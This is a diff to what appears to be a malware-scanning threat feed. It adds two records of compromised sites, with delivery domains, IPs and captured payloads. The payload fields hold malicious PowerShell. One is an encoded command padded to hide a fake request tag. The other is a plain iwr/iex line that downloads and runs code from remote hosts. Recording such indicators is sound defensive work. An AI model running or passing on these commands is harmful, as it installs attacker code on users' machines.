@@ -616,5 +616,47 @@
     ],
     "ReportId": "cmxo1iw4p155p0omlp2m1i2bh",
     "ScannedAt": "2026-12-15T01:46:16.306000+00:00"
+  },
+  {
+    "UrlDomain": "loveworldvirtualchurch.org.uk",
+    "DeliveryUrl": [
+      "sky.dolcefantasia.us",
+      "productionmaza.cfd"
+    ],
+    "PayloadUrl": [],
+    "IP": [
+      "159.195.54.9"
+    ],
+    "Related": [],
+    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmxo26n9b15ah0omlmbma8jo7",
+    "ScannedAt": "2026-12-15T02:04:44.554000+00:00"
+  },
+  {
+    "UrlDomain": "mrsurdushayari.com",
+    "DeliveryUrl": [
+      "ballardinteractive.com"
+    ],
+    "PayloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "IP": [
+      "172.67.188.247"
+    ],
+    "Related": [
+      {
+        "Value": "nersdeoyioyrpr.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "iwr https://ballardinteractive[.]com/OT -UseBasicParsing | Out-Null;iex(irm nersdeoyioyrpr[.]com/h);exit",
+    "ResolvedDownloadUrl": [
+      "https://ballardinteractive.com/OT",
+      "https://nersdeoyioyrpr.com/h"
+    ],
+    "ReportId": "cmxo26j32159s0oml439fxy5d",
+    "ScannedAt": "2026-12-15T02:04:39.154000+00:00"
   }
 ]
